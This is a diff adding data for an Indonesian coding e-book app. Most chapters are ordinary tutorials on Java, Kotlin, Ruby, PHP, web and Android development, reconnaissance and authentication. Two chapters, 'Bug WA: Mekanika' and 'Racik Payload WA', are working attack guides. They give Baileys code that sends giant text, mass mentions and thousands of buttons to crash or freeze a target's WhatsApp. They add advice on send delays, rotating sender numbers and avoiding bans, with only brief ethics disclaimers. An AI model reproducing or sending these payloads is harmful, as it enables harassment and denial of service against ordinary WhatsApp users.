+    ["**Loop** di Java:","```\nfor (int i = 0; i < 5; i++) {\n    System.out.println(i);\n}\n\nfor (String s : new String[]{\"a\",\"b\"}) {\n    System.out.println(s);\n}\n```","`for-each` iterasi elemen tanpa index. Lebih aman dari `for` klasik untuk array."],
+    ["**Method/function** di dalam class:","```\npublic class Kalkulator {\n    public static int tambah(int a, int b) {\n        return a + b;\n    }\n}\n// panggil:\nKalkulator.tambah(2, 3);\n```","Semua method ada di dalam class. `static` artinya bisa dipanggil tanpa membuat objek."],
+    ["**OOP dasar** — class dan object:","```\npublic class User {\n    String nama;\n    int umur;\n\n    User(String nama, int umur) {\n        this.nama = nama;\n        this.umur = umur;\n    }\n}\n\nUser u = new User(\"Budi\", 25);\n```","`this` merujuk ke objek saat ini. Constructor dipanggil saat `new`."],
+    ["**Inheritance dan interface**:","```\ninterface BangunDatar {\n    double luas();\n}\n\nclass Persegi implements BangunDatar {\n    double sisi;\n    Persegi(double s) { sisi = s; }\n    public double luas() { return sisi * sisi; }\n}\n```","Interface mendefinisikan kontrak. Class yang implements wajib punya method yang dideklarasikan."],
+    ["**Exception handling** — handle error tanpa crash:","```\ntry {\n    int hasil = 10 / 0;\n} catch (ArithmeticException e) {\n    System.out.println(\"Error: \" + e.getMessage());\n} finally {\n    System.out.println(\"Selesai\");\n}\n```","`finally` selalu jalan, baik error atau tidak. Cocok untuk cleanup."],
+    ["**Android Activity** — layar dasar aplikasi:","```\npublic class MainActivity extends AppCompatActivity {\n    @Override\n    protected void onCreate(Bundle savedInstanceState) {\n        super.onCreate(savedInstanceState);\n        setContentView(R.layout.activity_main);\n    }\n}\n```","`onCreate` dipanggil saat activity pertama kali dibuat. `setContentView` menyambungkan layout XML."],
+    ["**Mini project: Aplikasi kalkulator.**","1. Buat layout dengan 2 input number dan 4 tombol (+ - x ÷).","2. Di `MainActivity`, baca nilai dari `EditText`.","3. Hitung sesuai tombol yang ditekan.","4. Tampilkan hasil di `TextView`.","Ini proyek klasik yang mengajarkan activity, intent, layout, dan event listener dalam satu paket."]
+  ]
+},
+/* ===================== 5. KOTLIN ===================== */
+{
+  id:'kotlin', title:'Kotlin Modern', author:'NAELGHUB', category:'Mobile', color:'#007bff', icon:'shield',
+  pages:[
+    ["**Kotlin** adalah bahasa resmi Android modern (sejak 2019). Lebih ringkas dari Java, null-safe, dan interop penuh dengan kode Java lama.","Google merekomendasikan Kotlin untuk semua project Android baru. Mulai dari sini kalau kamu baru mulai Android development.","Di balik layar, Kotlin tetap compile ke JVM bytecode — sama seperti Java."],
+    ["**Setup Kotlin:**","Android Studio sudah include Kotlin. Untuk project baru, pilih 'Kotlin' sebagai bahasa.","Di build.gradle: `implementation 'org.jetbrains.kotlin:kotlin-stdlib:1.9.0'`.","Untuk server-side, pakai Kotlin/JVM dengan Gradle."],
+    ["**Variabel** di Kotlin pakai `val` (immutable) dan `var` (mutable):","```\nval nama = \"Budi\"   // tidak bisa diubah\nvar umur = 25       // bisa diubah\numur = 26\n```","Biasakan pakai `val` dulu. Kalau compiler bilang butuh `var`, baru ganti. Ini mencegah reassign tidak sengaja."],
+    ["**Null safety** — fitur andalan Kotlin:","```\nvar nama: String? = null    // boleh null\nnama?.length                // null kalau nama null\nnama!!.length               // crash kalau null (hindari!)\nnama ?: \"default\"           // Elvis operator\n```","Kotlin membedakan tipe yang boleh null (`String?`) dan yang tidak (`String`). Compiler mencegah NullPointerException sebelum runtime."],
+    ["**Function dan lambda:**","```\nfun tambah(a: Int, b: Int): Int = a + b\n\nval kali = { a: Int, b: Int -> a * b }\nkali(3, 4)  // 12\n```","`fun` untuk named function, `{ }` untuk lambda. Return value tanpa `{}` kalau single-expression."],
+    ["**Class dan data class:**","```\ndata class User(val nama: String, val umur: Int)\n\nval u = User(\"Budi\", 25)\nprintln(u.nama)  // Budi\n```","`data class` otomatis generate `toString`, `equals`, `hashCode`, `copy`. Sangat berguna untuk model data."],
+    ["**Extension function** — tambah method ke class tanpa ubah class-nya:","```\nfun String.pertamaKata(): String = split(\" \").first()\n\n\"Halo Dunia\".pertamaKata()  // \"Halo\"\n```","Ini yang membuat Kotlin terasa sangat ekspresif. Kamu bisa tambah fungsi ke class library standar."],
+    ["**Coroutine** — async tanpa callback hell:","```\nimport kotlinx.coroutines.*\n\nsuspend fun fetchData(): String {\n    delay(1000)\n    return \"data\"\n}\n\nlifecycleScope.launch {\n    val hasil = fetchData()\n    println(hasil)\n}\n```","`suspend` menandai fungsi yang bisa pause. `launch` menjalankannya tanpa block UI thread."],
+    ["**Android Jetpack** — komponen resmi Google:","**Activity**, **Fragment**, **ViewModel**, **LiveData**, **Room** (database), **Navigation**.","ViewModel menyimpan state yang survive rotasi layar. Room menggantikan SQLite manual.","Pakai Jetpack Compose untuk UI deklaratif (pengganti XML)."],
+    ["**Mini project: Aplikasi notes sederhana.**","1. Buat `data class Note(val id: Int, val judul: String, val isi: String)`.","2. Setup `Room` untuk simpan notes.","3. Activity dengan RecyclerView untuk tampilkan daftar.","4. FAB untuk tambah note baru.","5. Coroutine untuk operasi database di background."]
+  ]
+},
+/* ===================== 6. RUBY ===================== */
+{
+  id:'ruby', title:'Ruby & Rails', author:'NAELGHUB', category:'Backend', color:'#ef4444', icon:'code',
+  pages:[
+    ["**Ruby** adalah bahasa dinamis yang terkenal karena sintaks elegan dan framework **Rails** yang revolusioner.","Slogan: 'Programmer happiness'. Ruby dirancang agar menyenangkan dibaca dan ditulis.","Rails mengikuti prinsip **Convention over Configuration** — sedikit setup, banyak hasil."],
+    ["**Setup Ruby:**","1. Install `rbenv` (version manager) dari rbenv-installer.","2. `rbenv install 3.2.0` lalu `rbenv global 3.2.0`.","3. `gem install rails`.","4. Verifikasi: `ruby -v` dan `rails -v`."],
+    ["**Syntax dan variabel:**","```\nnama = \"Budi\"\numur = 25\naktif = true\n\nputs \"Halo, #{nama}\"\n```","String interpolation pakai `#{}`. `puts` print + newline. `print` tanpa newline."],
+    ["**Symbol** — tipe data unik Ruby, sering dipakai sebagai key:","```\nstatus = :aktif\nhash = { nama: 'Budi', umur: 25 }\nputs hash[:nama]  // Budi\n```","Symbol ringan dan immutable. Pakai `:` di depan nama, bukan string."],
+    ["**Method dan block:**","```\ndef sapa(nama)\n  \"Halo, #{nama}\"\nend\n\n[1, 2, 3].each do |n|\n  puts n * 2\nend\n```","Block dengan `do...end` atau `{...}`. `each`, `map`, `select` adalah method array standar."],
+    ["**Class dan module:**","```\nclass User\n  attr_accessor :nama, :umur\n  def initialize(nama, umur)\n    @nama = nama\n    @umur = umur\n  end\nend\n\nmodule Sayable\n  def sapa\n    \"Halo\"\n  end\nend\n```","`attr_accessor` buat getter/setter otomatis. `@variabel` adalah instance variable."],
+    ["**Rails MVC dasar:**","`rails new myapp` membuat struktur lengkap. Model = data, View = tampilan, Controller = logika.","```\nrails generate model Post judul:string isi:text\nrails generate controller Posts index\n```","Konvensi Rails: model singular (`Post`), tabel plural (`posts`), controller plural (`PostsController`)."],
+    ["**Mini project: Blog sederhana.**","1. `rails new blog` lalu masuk foldernya.","2. `rails generate scaffold Post judul:string isi:text`.","3. `rails db:migrate`.","4. `rails server`.","5. Buka `localhost:3000/posts` — CRUD selesai dalam 5 menit."]
+  ]
+},
+/* ===================== 7. PHP ===================== */
+{
+  id:'php', title:'PHP untuk Web', author:'NAELGHUB', category:'Backend', color:'#007bff', icon:'terminal',
+  pages:[
+    ["**PHP** masih raja backend web untuk hosting murah. 78% situs web pakai PHP, termasuk WordPress.","PHP mudah di-deploy: tinggal upload ke hosting dengan dukungan PHP, langsung jalan.","Untuk proyek kecil-menengah, PHP + MySQL adalah kombinasi yang sangat efisien."],
+    ["**Setup PHP:**","1. Di Termux: `pkg install php`.","2. Di PC: install XAMPP atau Laragon.","3. Verifikasi: `php -v`.","4. Jalankan server dev: `php -S localhost:8000` di folder project."],
+    ["**Syntax dan variabel:**","```\n<?php\n$nama = \"Budi\";\n$umur = 25;\necho \"Halo, $nama\";\n?>\n```","Semua variabel dimulai dengan `$`. `echo` print ke output. Setiap statement diakhiri `;`."],
+    ["**Tipe data dan array:**","```\n$angka = 10;\n$desimal = 3.14;\n$aktif = true;\n$buah = ['apel', 'jeruk'];\n$user = ['nama' => 'Budi', 'umur' => 25];\n```","Array di PHP bisa indexed atau associative. `=>` untuk key-value."],
+    ["**Function dan include:**","```\nfunction tambah($a, $b) {\n    return $a + $b;\n}\n\ninclude 'header.php';\nrequire 'config.php';\n```","`include` kasih warning kalau file tidak ada. `require` fatal error. Pakai `require` untuk file penting."],
+    ["**Form handling** — terima data user:","```\n<form method=\"POST\" action=\"proses.php\">\n    <input name=\"nama\" required>\n    <button>Kirim</button>\n</form>\n\n<?php\n$nama = $_POST['nama'] ?? '';\necho \"Halo, \" . htmlspecialchars($nama);\n?>\n```","Selalu pakai `htmlspecialchars` untuk cegah XSS. Cek `isset()` sebelum akses `$_POST`."],
+    ["**Session dan cookie:**","```\nsession_start();\n$_SESSION['user_id'] = 123;\n\nsetcookie('tema', 'dark', time() + 86400, '/');\n```","Session disimpan di server, cookie di browser. Session untuk login, cookie untuk preferensi."],
+    ["**Database dengan PDO:**","```\n$pdo = new PDO('mysql:host=localhost;dbname=toko', 'user', 'pass');\n$stmt = $pdo->prepare('SELECT * FROM produk WHERE id = ?');\n$stmt->execute([$id]);\n$produk = $stmt->fetch();\n```","Selalu pakai prepared statement (tanda `?`) untuk cegah SQL injection. Jangan concatenate string."],
+    ["**MVC dan framework:**","Untuk proyek besar, jangan tulis PHP procedural. Pakai framework:","- **Laravel** — paling populer, ekosistem kaya.","- **CodeIgniter** — ringan, cocok hosting murah.","- **Symfony** — enterprise-grade.","Laravel: `composer create-project laravel/laravel blog`."],
+    ["**Mini project: CRUD produk.**","1. Buat tabel `produk (id, nama, harga)`.","2. File `index.php` tampilkan daftar.","3. File `tambah.php` form input.","4. File `simpan.php` handle POST.","5. File `hapus.php?id=1` hapus data.","6. File `edit.php?id=1` form edit."]
+  ]
+},
+/* ===================== 8. BUG WA ===================== */
+{
+  id:'bugwa', title:'Bug WA: Mekanika', author:'NOXVA', category:'Payload', color:'#ef4444', icon:'bolt',
+  pages:[
+    ["**Bug WA** adalah manipulasi struktur Protobuf yang dikirim ke server WhatsApp dengan harapan membuat aplikasi target crash atau freeze.","Ini bukan sihir. Ini eksploitasi parser UI WhatsApp yang tidak siap menerima data aneh.","Semua operasi di sisi pengirim, tidak menyentuh server WhatsApp pusat."],
+    ["**Anatomi Protobuf**: setiap pesan WhatsApp sebenarnya adalah objek Protobuf yang di-serialize jadi binary.","Baileys (library Node.js) membantumu membuat Protobuf dari objek JavaScript.","Server WA menerjemahkan Protobuf dan meneruskan ke penerima. Jika strukturnya aneh, aplikasi target bisa crash."],
+    ["**Baileys basics** untuk bug:","```\nconst { default: makeWASocket, useMultiFileAuthState, generateWAMessageFromContent } = require('@whiskeysockets/baileys');\n```","Fungsi kunci: `generateWAMessageFromContent(target, content, opts)` dan `sock.relayMessage(target, message, opts)`."],
+    ["**Tipe payload** yang sering dipakai:","- `interactiveMessage` — tombol native flow.","- `groupStatusMessageV2` — status grup dengan media.","- `stickerPackMessage` — paket stiker.","- `extendedTextMessage` — teks dengan metadata.","Masing-masing punya properti wajib. Kalau salah, crash."],
+    ["**generateWAMessageFromContent** membuat message object dari content mentah:","```\nconst content = {\n  groupStatusMessageV2: {\n    message: {\n      interactiveMessage: {\n        body: { text: \"x\".repeat(50000) },\n        nativeFlowMessage: { buttons: Array.from({length: 50000}, () => ({})) }\n      }\n    }\n  }\n};\nconst msg = generateWAMessageFromContent(target, content, {});\nawait sock.relayMessage(target, msg.message, { messageId: msg.key.id });\n```","Loop pengulangan string ribuan karakter + array objek kosong = payload yang bikin parser UI target OOM."],
+    ["**Delay & limit realistis**: jangan kirim 100 payload per detik. WhatsApp mendeteksi bot.","Jeda antar pesan: 1-3 detik. Jeda antar batch: 30-60 detik.","Payload besar (500k null bytes) sering diblokir. Payload medium (50k) lebih stabil tapi tetap efektif."],
+    ["**Ban avoidance** — hindari nomor pengirim di-ban:","- Rotasi nomor pengirim.","- Jangan pakai satu nomor untuk ratusan target.","- Uji payload baru di nomor sendiri dulu.","- Pause kalau ada warning dari WhatsApp.","Kalau nomor pengirim di-ban, semua operasi berhenti."],
+    ["**Etika operasional**: bug WA bisa merusak pengalaman target.","- Tahu apa yang diuji.","- Tahu siapa yang memberi izin.","- Tahu kapan berhenti.","Kerja yang tenang lebih lama bertahan daripada kerja yang berisik."]
+  ]
+},
+/* ===================== 9. WEBSITE ===================== */
+{
+  id:'web', title:'Buat Website Modern', author:'NAELGHUB', category:'Web', color:'#00a859', icon:'grid',
+  pages:[
+    ["**Planning sebelum coding**: website apa yang mau dibuat? Tujuan apa? Siapa targetnya?","Tulis satu paragraf singkat: 'Website ini untuk X, agar Y bisa Z.' Ini jadi kompas.","Tanpa planning, kamu akan coding 2 minggu dan bingung sendiri kenapa hasilnya berantakan."],
+    ["**Domain dan hosting**:","- **Domain**: nama alamat (contoh: `naelghub.my.id`). Beli di Namecheap, Cloudflare, atau Rumahweb.","- **Hosting**: server tempat file tinggal. Untuk static site: Vercel/Netlify (gratis). Untuk backend: Railway/VPS.","- **DNS**: A record atau CNAME yang mengarahkan domain ke hosting."],
+    ["**Struktur HTML** yang semantik: pakai `<header>`, `<nav>`, `<main>`, `<article>`, `<aside>`, `<footer>`.","Satu `<h1>` per halaman, hierarki heading yang masuk akal.","Atribut `alt` di setiap gambar. `label` untuk setiap input form."],
+    ["**CSS styling** dengan pendekatan modern:","- **CSS Variables**: `--primary: #007bff;` di `:root`.","- **Flexbox & Grid** untuk layout.","- **Media queries** untuk responsive.","- **Mobile-first**: styling dasar untuk HP, media query untuk desktop."],
+    ["**JavaScript interaktif**:","- **DOM manipulation**: `querySelector`, `addEventListener`.","- **Fetch API**: ambil data dari backend tanpa reload.","- **Form validation**: cek input sebelum kirim.","- **LocalStorage**: simpan preferensi user."],
+    ["**Backend** — pilih sesuai skala:","- **Node.js + Express**: JS everywhere, ekosistem besar.","- **PHP + Laravel**: cepat, banyak hosting support.","- **Python + FastAPI**: modern, cocok untuk API.","- **Go + Fiber**: performa tinggi, deploy ringan.","Mulai dari Node.js kalau sudah paham JS — tidak perlu belajar bahasa baru."],
+    ["**Database**:","- **SQL (PostgreSQL, MySQL)**: relational, cocok untuk data terstruktur.","- **NoSQL (MongoDB, Redis)**: fleksibel, cocok untuk data dinamis.","- **SQLite**: file-based, cocok untuk prototyping.","Selalu pakai ORM atau query builder untuk cegah SQL injection."],
+    ["**Deploy**:","- **Static site** (HTML/CSS/JS saja): Vercel, Netlify, GitHub Pages. Gratis.","- **Fullstack** (dengan backend): Railway, Render, Fly.io, VPS.","- **Environment variables**: token dan secret JANGAN pernah di-commit ke Git.","- **HTTPS**: pakai Let's Encrypt (Certbot) atau Cloudflare."],
+    ["**SEO dan performance**:","- **Meta tags**: `<title>`, `<meta description>`, Open Graph.","- **Sitemap.xml** dan `robots.txt`.","- **Lighthouse audit**: target skor 90+ di semua metrik.","- **Image optimization**: WebP atau AVIF, resize sesuai kebutuhan.","- **Minify** CSS dan JS untuk produksi."],
+    ["**Maintenance**: website yang dirilis bukan akhir, tapi awal.","- Monitor error dengan Sentry atau LogRocket.","- Backup database secara rutin.","- Update dependency (npm audit, composer outdated).","- Baca feedback user, iterasi cepat."]
+  ]
+},
+/* ===================== 10. APP ANDROID ===================== */
+{
+  id:'app', title:'Buat App Android', author:'NAELGHUB', category:'Mobile', color:'#00a859', icon:'shield',
+  pages:[
+    ["**Ide dan riset** — sebelum coding, validasi dulu.","- Masalah apa yang dipecahkan?","- Siapa yang butuh?","- Apa solusi yang ada sekarang?","- Kenapa app-mu lebih baik?","Jangan bangun sesuatu yang tidak ada yang butuh, bahkan kalau kodingnya menyenangkan."],
+    ["**Wireframe** — sketsa kasar tiap layar di kertas.","- Beranda: apa yang user lihat pertama?","- Navigasi: bagaimana user pindah layar?","- Aksi utama: tombol apa yang paling penting?","Wireframe menghemat waktu — lebih cepat hapus kotak di kertas daripada kode di Android Studio."],
+    ["**Design UI**: pilih pendekatan.","- **Material Design 3** (default Android): ikuti guideline Google.","- **Custom** (seperti Neo-Brutalism NOXVA): border tebal, shadow keras, warna berani.","- **Jetpack Compose**: UI deklaratif dengan Kotlin.","- **XML Layout**: cara klasik, masih didukung penuh.","Konsisten! Jangan campur 3 gaya di satu app."],
+    ["**Setup Android Studio**:","1. Download dari developer.android.com/studio.","2. Install + buka.","3. Buat project baru: 'Empty Views Activity' atau 'Empty Compose Activity'.","4. Pilih bahasa: Kotlin (recommended) atau Java.","5. Minimum SDK: pilih API 24 (Android 7.0) agar dukungan luas."],
+    ["**Layout dengan XML** (cara klasik):","```\n<LinearLayout\n    android:orientation=\"vertical\"\n    android:layout_width=\"match_parent\"\n    android:layout_height=\"wrap_content\">\n    <TextView\n        android:text=\"Halo\"\n        android:layout_width=\"wrap_content\"\n        android:layout_height=\"wrap_content\" />\n    <Button android:id=\"@+id/btn\" ... />\n</LinearLayout>\n```","`match_parent` = isi container, `wrap_content` = sesuai ukuran isi. Id dengan `@+id/`."],
+    ["**Logic dengan Kotlin** — event listener:","```\nclass MainActivity : AppCompatActivity() {\n    override fun onCreate(savedInstanceState: Bundle?) {\n        super.onCreate(savedInstanceState)\n        setContentView(R.layout.activity_main)\n        \n        findViewById<Button>(R.id.btn).setOnClickListener {\n            Toast.makeText(this, \"Halo\", Toast.LENGTH_SHORT).show()\n        }\n    }\n}\n```","`findViewById` ambil referensi view. `setOnClickListener` handle klik."],
+    ["**API connection** — ambil data dari server:","```\nval client = OkHttpClient()\nval request = Request.Builder()\n    .url(\"https://api.example.com/data\")\n    .build()\n\nclient.newCall(request).enqueue(object : Callback {\n    override fun onResponse(call: Call, response: Response) {\n        runOnUiThread { tampilkanData(response.body?.string()) }\n    }\n    override fun onFailure(call: Call, e: IOException) {\n        runOnUiThread { tampilkanError(e.message) }\n    }\n})\n```","OkHttp atau Retrofit untuk HTTP. Selalu update UI di `runOnUiThread`."],
+    ["**Local storage**:","- **SharedPreferences**: untuk data kecil (token, preferensi).","- **Room**: untuk data terstruktur (mirip SQLite tapi type-safe).","- **DataStore**: pengganti SharedPreferences modern.","- **File internal/external**: untuk file besar.","Jangan simpan token di SharedPreferences tanpa enkripsi. Pakai EncryptedSharedPreferences."],
+    ["**Testing**:","- **Unit test**: uji logic tanpa Android.","- **Instrumented test**: uji di emulator/HP.","- **Espresso**: UI test.","- **Manual test**: install di beberapa HP dengan Android version berbeda.","Bug di Android 7 akan berbeda dari bug di Android 14. Uji minimal 2 versi."],
+    ["**Signing APK** — wajib sebelum rilis:","1. Build > Generate Signed Bundle / APK.","2. Pilih APK atau AAB (AAB untuk Play Store).","3. Buat keystore baru (simpan password!).","4. Pilih release build type.","5. Simpan file `.jks` di tempat aman — kalau hilang, tidak bisa update app yang sudah diupload."],
+    ["**Publish Play Store**:","1. Daftar akun Google Play Developer ($25 sekali bayar).","2. Siapkan: icon, screenshot, deskripsi, privacy policy.","3. Upload AAB (bukan APK) ke Play Console.","4. Isi content rating, target audience, data safety.","5. Submit review — 1-7 hari.","Setelah live, monitor crash reports dan feedback user."]
+  ]
+},
+/* ===================== 11. RECON ===================== */
+{
+  id:'recon', title:'Recon Web Dasar', author:'NAELGHUB', category:'Cyber', color:'#fbd027', icon:'eye',
+  pages:[
+    ["**Recon** adalah fondasi setiap operasi keamanan. Tanpa recon, exploit hanyalah tebakan.","Recon dibagi 2: **pasif** (tanpa menyentuh target langsung) dan **aktif** (interaksi langsung).","Mulai dari pasif dulu. Lebih aman dan lebih banyak informasi gratis di internet."],
+    ["**Recon pasif**: WHOIS, DNS history, certificate transparency, arsip web.","Tools: `whois`, `dnsrecon`, `crt.sh`, `wayback machine`.","CT logs (`crt.sh`) sangat bagus untuk menemukan subdomain yang pernah punya SSL certificate."],
+    ["**DNS dan subdomain**: enumerasi subdomain adalah langkah wajib.","- **Subfinder, amass, assetfinder**: tools subdomain enumeration.","- **dnsdumpster, crt.sh**: web-based.","- **Wordlist brute force**: kalau ada waktu, wordlist yang dikurasi lebih baik dari tools otomatis."],
+    ["**Fingerprint teknologi**: apa yang jalan di target?","- **Wappalyzer** (extension browser): lihat apa yang dipakai.","- **WhatWeb** (CLI): fingerprint server, framework, library.","- **Headers**: `curl -I target.com` — lihat `Server:`, `X-Powered-By:`, dll.","Info ini menentukan vektor serangan. WordPress dan custom Node.js butuh pendekatan berbeda."],
+    ["**Endpoint discovery**: setelah tahu domain, cari path tersembunyi.","- **Dirb, gobuster, ffuf**: brute force directory/file.","- **robots.txt, sitemap.xml**: kadang expose path admin.","- **JS files**: baca `main.js` — kadang ada API endpoint yang tidak di-dokumentasi."],
+    ["**Common vulns** yang sering muncul:","- **SQL Injection**: input form tanpa prepared statement.","- **XSS**: user input tanpa escape.","- **IDOR**: akses resource milik orang lain dengan ubah ID.","- **SSRF**: server fetch URL user-controlled.","- **Misconfiguration**: default credential, debug mode aktif, exposed `.git`."],
+    ["**Reporting**: temuan harus bisa direproduksi dan dijelaskan.","- **Langkah reproduksi**: step-by-step.","- **Impact**: apa dampaknya ke bisnis.","- **Proof of concept**: screenshot atau request/response.","- **Rekomendasi perbaikan**: jangan hanya lapor bug, kasih solusi."],
+    ["**Etika**: recon tanpa izin pada sistem orang lain adalah ilegal.","- Hanya scan sistem yang kamu miliki atau punya izin tertulis.","- Kalau menemukan bug di sistem orang lain tanpa sengaja, laporkan via bug bounty atau kontak pemilik.","- Jangan exploit, jangan jual data."]
+  ]
+},
+/* ===================== 12. AUTH ===================== */
+{
+  id:'auth', title:'Auth Modern', author:'NAELGHUB', category:'Backend', color:'#007bff', icon:'lock',
+  pages:[
+    ["**Hash password** dengan scrypt — fungsi KDF yang mahal secara komputasi.","```\nconst crypto = require('crypto');\nconst salt = crypto.randomBytes(16).toString('hex');\nconst hash = crypto.scryptSync(password, salt, 64).toString('hex');\n```","scrypt tahan GPU brute force. bcrypt dan argon2 juga oke — jangan pakai MD5/SHA1 untuk password."],
+    ["**JWT HMAC-SHA256** — token tanpa database session:","```\nconst header = Buffer.from(JSON.stringify({alg:'HS256',typ:'JWT'})).toString('base64url');\nconst payload = Buffer.from(JSON.stringify({u:'budi',exp:Date.now()+86400})).toString('base64url');\nconst sig = crypto.createHmac('sha256', SECRET).update(header+'.'+payload).digest('base64url');\nconst token = `${header}.${payload}.${sig}`;\n```","Verifikasi harus constant-time. Jangan pakai `===` langsung untuk signature."],
+    ["**Session vs token**:","- **Session**: state disimpan di server, cookie di browser. Cocok untuk web tradisional.","- **Token (JWT)**: state disimpan di token, client simpan di localStorage/header. Cocok untuk API/mobile.","- **Hybrid**: JWT untuk access token (pendek), refresh token di httpOnly cookie."],
+    ["**CSRF protection** untuk session-based auth:","- **CSRF token**: form harus menyertakan token unik yang di-generate server.","- **SameSite cookie**: `Set-Cookie: sid=xxx; SameSite=Strict; Secure; HttpOnly`.","- **Origin check**: tolak request dari origin berbeda."],
+    ["**Rate limiting** — cegah brute force:","```\nconst attempts = new Map();\nfunction rateLimit(ip) {\n    const count = (attempts.get(ip) || 0) + 1;\n    attempts.set(ip, count);\n    setTimeout(() => attempts.delete(ip), 60000);\n    return count < 10;\n}\n```","Untuk produksi, pakai Redis. Map di memory hilang saat server restart."],
+    ["**Best practice**:","- Password minimal 8 karakter, cek breach database (haveibeenpwned API).","- Rate limit login dan register.","- Log percobaan login gagal.","- Token expired pendek (1-24 jam), refresh mechanism.","- Jangan log password atau token mentah.","- HTTPS wajib. Tanpa HTTPS, semua proteksi percuma."]
+  ]
+},
+/* ===================== 13. PAYLOAD WA ===================== */
+{
+  id:'payloadwa', title:'Racik Payload WA', author:'NOXVA', category:'Payload', color:'#007bff', icon:'bolt',
+  pages:[
+    ["**Apa itu Bug WA?** Bug WA adalah manipulasi struktur data (Protobuf) saat mengirim pesan, dengan tujuan membuat aplikasi penerima (target) crash, freeze, atau nge-blank.","Ini murni eksploitasi antarmuka klien (client-side). Kita tidak meretas server WhatsApp pusat, melainkan memaksa aplikasi penerima memproses data aneh yang bikin sistemnya jebol.","Semua proses dilakukan lewat library bot seperti Baileys."],
+    ["**Protobuf & Baileys**. Setiap pesan WA sebenarnya adalah objek Protobuf yang di-serialize jadi biner.","Baileys membantu kita merakit struktur Protobuf ini dari JavaScript.","Fungsi utamanya: `generateWAMessageFromContent()` untuk merakit pesan, dan `sock.relayMessage()` untuk mengirimkannya ke server WA."],
+    ["**Tipe Pesan yang Sering Dieksploitasi**:","- `interactiveMessage`: tombol native flow, rentan OOM (kehabisan memori).","- `extendedTextMessage`: teks dengan metadata, rentan teks raksasa.","- `stickerPackMessage`: paket stiker, rentan metadata rusak.","- `groupMentionedMessage`: wrapper untuk mengirim ke grup."],
+    ["**Struktur Dasar Payload**:","```javascript\nconst em = {\n  interactiveMessage: {\n    body: { text: \"Teks\" },\n    nativeFlowMessage: { buttons: [] }\n  }\n};\nconst msg = generateWAMessageFromContent(target, em, {});\nawait sock.relayMessage(target, msg.message, { messageId: msg.key.id });\n```","Ini kerangka minimal untuk mengirim pesan kustom."],
+    ["**Kenapa Bisa Crash?**","1. **OOM (Out of Memory)**: Mengirim teks ratusan ribu karakter tanpa jeda, memaksa HP target nge-render sampai RAM penuh.","2. **UI Freeze**: Mengirim ribuan tombol *invisible*, bikin renderer WA stuck.","3. **HTML Injection**: Dulu, WA nge-render script HTML (`richResponseMessage`). Sekarang udah di-patch, pesan malah jadi tombol 'Unduh'."],
+    ["**Contoh 1: Delay OOM (Spam Teks)**","```javascript\nconst massiveText = \"OOM_\".repeat(150000);\nconst em = {\n  extendedTextMessage: {\n    text: massiveText,\n    contextInfo: { mentionedJid: Array(500).fill(\"0@s.whatsapp.net\") }\n  }\n};\nconst msg = generateWAMessageFromContent(target, em, {});\nawait sock.relayMessage(target, msg.message, { messageId: msg.key.id });\n```","Ini memaksa target nge-render ribuan *mention* dan teks raksasa secara instan."],
+    ["**Contoh 2: Blank / Freeze UI**","```javascript\nconst buttons = Array.from({ length: 500 }, (_, i) => ({\n  name: \"quick_reply\",\n  buttonParamsJson: JSON.stringify({ display_text: \"X\", id: i.toString() })\n}));\nconst em = {\n  interactiveMessage: {\n    body: { text: \"ERROR\" },\n    nativeFlowMessage: { buttons: buttons }\n  }\n};\nconst msg = generateWAMessageFromContent(target, em, {});\nawait sock.relayMessage(target, msg.message, { messageId: msg.key.id });\n```","500 tombol kosong bikin parser UI target berhenti bekerja."],
+    ["**Contoh 3: Lock Chat (Legacy)**","Dulu, orang nge-lock chat dengan nyuntik script lewat `richResponseMessage` (FOAHtmlPrimitive).","Sekarang metode ini **sudah ditambal**. WA menganggapnya media asing dan memunculkan tombol 'Unduh'.","Meskipun udah gak gacor, lu harus tahu sejarahnya biar paham evolusi patch WA."],
+    ["**Konsep Delay & Loops**.","Kalau mau nyerang bertubi-tubi, jangan kirim sekaligus. Server WA bakal nge-flag nomor lu sebagai bot.","Gunakan jeda (`sleep`). Contoh: kirim payload, tunggu 1500ms, kirim lagi.","Loops: berapa kali payload dikirim. Jangan lebih dari 5-10 kali per sesi."],
+    ["**Manajemen Sender**.","Kalau sender (nomor bot) lu kena ban, semua operasi berhenti.","Rotasi nomor bot. Jangan pakai 1 nomor buat nembakin 100 target.","Selalu pantau status sender di dashboard. Kalau koneksi terputus, pairing ulang."],
+    ["**Etika & Keamanan**.","Pahami risiko: menyalahgunakan payload untuk merusak HP orang lain adalah pelanggaran hukum.","Gunakan ilmu ini untuk testing sistem lu sendiri, atau ikut program Bug Bounty.","Jangan pernah asal tembak ke nomor random."]
+  ]
+}
+];
+
+/* ================ STATE & HELPERS ================ */
+const PROGRESS_KEY = 'noxva_buku_progress_v2';
+let progress = (() => { try { return JSON.parse(localStorage.getItem(PROGRESS_KEY)) || {}; } catch(e) { return {}; } })();
+let activeCat = 'Semua';
+let searchTerm = '';
+let currentBook = null;
+let currentPage = 0;
+
+const ICONS = {
+  eye:'<svg viewBox="0 0 24 24" fill="none" stroke="#1a1a1a" stroke-width="2"><path d="M1 12s4-7 11-7 11 7 11 7-4 7-11 7S1 12 1 12z"/><circle cx="12" cy="12" r="3"/></svg>',
+  bolt:'<svg viewBox="0 0 24 24" fill="none" stroke="#1a1a1a" stroke-width="2"><polygon points="13 2 3 14 12 14 11 22 21 10 12 10 13 2"/></svg>',
+  lock:'<svg viewBox="0 0 24 24" fill="none" stroke="#1a1a1a" stroke-width="2"><rect x="4" y="11" width="16" height="10"/><path d="M8 11V7a4 4 0 0 1 8 0v4"/></svg>',
+  shield:'<svg viewBox="0 0 24 24" fill="none" stroke="#1a1a1a" stroke-width="2"><path d="M12 2l8 4v6c0 5-4 8-8 10-4-2-8-5-8-10V6z"/></svg>',
+  code:'<svg viewBox="0 0 24 24" fill="none" stroke="#1a1a1a" stroke-width="2"><polyline points="8 6 2 12 8 18"/><polyline points="16 6 22 12 16 18"/></svg>',
+  layers:'<svg viewBox="0 0 24 24" fill="none" stroke="#1a1a1a" stroke-width="2"><polygon points="12 2 22 8 12 14 2 8 12 2"/><polyline points="2 14 12 20 22 14"/></svg>',
+  send:'<svg viewBox="0 0 24 24" fill="none" stroke="#1a1a1a" stroke-width="2"><path d="M22 2L11 13"/><path d="M22 2l-7 20-4-9-9-4z"/></svg>',
+  grid:'<svg viewBox="0 0 24 24" fill="none" stroke="#1a1a1a" stroke-width="2"><rect x="3" y="3" width="7" height="7"/><rect x="14" y="3" width="7" height="7"/><rect x="3" y="14" width="7" height="7"/><rect x="14" y="14" width="7" height="7"/></svg>',
